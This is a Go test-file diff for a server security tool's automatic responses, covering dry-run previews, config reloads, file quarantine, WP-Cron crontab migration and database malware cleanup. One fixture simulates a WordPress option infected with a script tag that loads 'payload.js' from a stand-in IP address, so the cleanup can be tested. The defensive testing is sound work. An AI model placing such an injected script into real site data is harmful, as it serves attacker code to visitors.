@@ -409,6 +409,50 @@ func TestDryRunFileResponsesHonorSwitchesAndSuppressions(t *testing.T) {
 	}
 }
 
+// Several checks can report one file. A preview for the first must leave the
+// others open as well.
+func TestDryRunLeavesEveryReportOfAFileOpen(t *testing.T) {
+	cfg, homes := fileResponseFixture(t, "")
+	cfg.AutoResponse.DryRun = nil
+	sink := dryRunSink(t)
+	f := responseFile(t, homes, "alice", "source.bin", []byte("test evidence"))
+	other := f
+	other.Check = "new_webshell_file"
+	findings := []alert.Finding{f, other}
+	if actions := AutoQuarantineFiles(cfg, findings); len(actions) != 0 || findings[0].AutoFileResponseEvaluated || findings[1].AutoFileResponseEvaluated {
+		t.Fatalf("actions = %+v, findings = %+v", actions, findings)
+	}
+	requirePreview(t, sink.records, quarantineOp, f.FilePath)
+
+	goLive(cfg)
+	if actions := AutoQuarantineFiles(cfg, findings[1:]); len(actions) != 1 || exists(f.FilePath) {
+		t.Fatalf("live actions = %+v", actions)
+	}
+}
+
+// The batch marks a report before the attempt, so a reload between the two has
+// to clear the mark.
+func TestReloadToDryRunClearsTheMarkOfAPlannedQuarantine(t *testing.T) {
+	cfg, homes := fileResponseFixture(t, "")
+	dryRunSink(t)
+	f := responseFile(t, homes, "alice", "source.bin", []byte("test evidence"))
+	info, err := os.Lstat(f.FilePath)
+	if err != nil {
+		t.Fatal(err)
+	}
+	f.AutoFileResponseEvaluated = true
+	cfg.AutoResponse.DryRun = nil
+	_, attempted := runQuarantineAttempt(cfg, &f, f.FilePath, info, false, false, func() (judgedContent, error) {
+		return judgedContent{}, nil
+	}, func(judgedContent) error {
+		t.Error("dry run applied the response")
+		return nil
+	})
+	if attempted || f.AutoFileResponseEvaluated {
+		t.Errorf("attempted = %t, evaluated = %t", attempted, f.AutoFileResponseEvaluated)
+	}
+}
+
 // The cleaner's own refusals are not previewed: a live run leaves such a file.
 func TestDryRunRecordsNothingForAFileTheCleanerRefuses(t *testing.T) {
 	cfg, homes := fileResponseFixture(t, "")
@@ -723,6 +767,31 @@ func TestDryRunWPCronMigration(t *testing.T) {
 	}
 }
 
+func TestReloadToDryRunStopsWPCronMigration(t *testing.T) {
+	const docroot = "/home/alice/public_html"
+	legacy := "# CSM WP-Cron " + docroot + "\n*/5 * * * * cd '" + docroot + "' && '/usr/local/bin/php' -d max_execution_time=300 wp-cron.php >/dev/null 2>&1\n"
+	spool := t.TempDir()
+	withWPCronSpoolDirs(t, spool)
+	if err := os.WriteFile(filepath.Join(spool, "alice"), []byte(legacy), 0o600); err != nil {
+		t.Fatal(err)
+	}
+	crontabs := &migrateCrontabMock{crontabs: map[string]string{"alice": legacy}, installs: map[string]string{}}
+	mock := crontabs.mock()
+	read := mock.runContextStdout
+	prev := config.Active()
+	t.Cleanup(func() { config.SetActive(prev) })
+	mock.runContextStdout = func(ctx context.Context, name string, args ...string) ([]byte, error) {
+		config.SetActive(&config.Config{})
+		return read(ctx, name, args...)
+	}
+	withMockCmd(t, mock)
+	cfg := wpCronMigrateConfig()
+	goLive(cfg)
+	if n := mustMigrateWPCronCrontabs(t, cfg); n != 0 || len(crontabs.installs) != 0 {
+		t.Fatalf("upgraded %d, installed %v after the reload", n, crontabs.installs)
+	}
+}
+
 // startShell runs a copy of the shell outside the system directories, which
 // automatic kill accepts as a target.
 func startShell(t *testing.T) (pid int, exited <-chan struct{}) {
@@ -1026,6 +1095,40 @@ func TestReloadToDryRunStopsDatabaseWrites(t *testing.T) {
 				t.Error("dry run holds a manual database command")
 			}
 		})
+	}
+}
+
+// The finding is no longer new once the reload has stopped its response, so it
+// needs the same second turn as one that was only previewed.
+func TestDatabaseResponseStoppedByReloadIsKeptForLater(t *testing.T) {
+	cfg, _ := databaseHost(t)
+	goLive(cfg)
+	dryRunSink(t)
+	prev := config.Active()
+	t.Cleanup(func() { config.SetActive(prev) })
+	writes := 0
+	mysqlclient.SetPerAccountQueryForTest(func(_ context.Context, _ mysqlclient.Creds, query string, _ ...any) ([]string, error) {
+		switch {
+		case strings.Contains(query, "SELECT option_value"):
+			return []string{`<script src="http://192.0.2.1/payload.js"></script>`}, nil
+		case strings.Contains(query, "SELECT user_id, meta_value"):
+			// The live response is about to end this session.
+			config.SetActive(&config.Config{})
+			return []string{"1\t" + `a:1:{s:2:"ip";s:10:"192.0.2.10";}`}, nil
+		case !strings.HasPrefix(query, "SELECT "):
+			writes++
+		}
+		return nil, nil
+	})
+	withOptionExec(t, func(string, []any) (int64, error) { writes++; return 1, nil })
+	f := databaseFindings()["option"]
+	AutoRespondDBMalware(cfg, []alert.Finding{f})
+	if writes != 0 {
+		t.Fatalf("%d writes after the reload", writes)
+	}
+	config.SetActive(nil)
+	if got := TakePreviewedDatabaseFindings(cfg, []alert.Finding{f}, nil); len(got) != 1 {
+		t.Fatalf("kept %+v for the next live run, want the finding", got)
 	}
 }
 
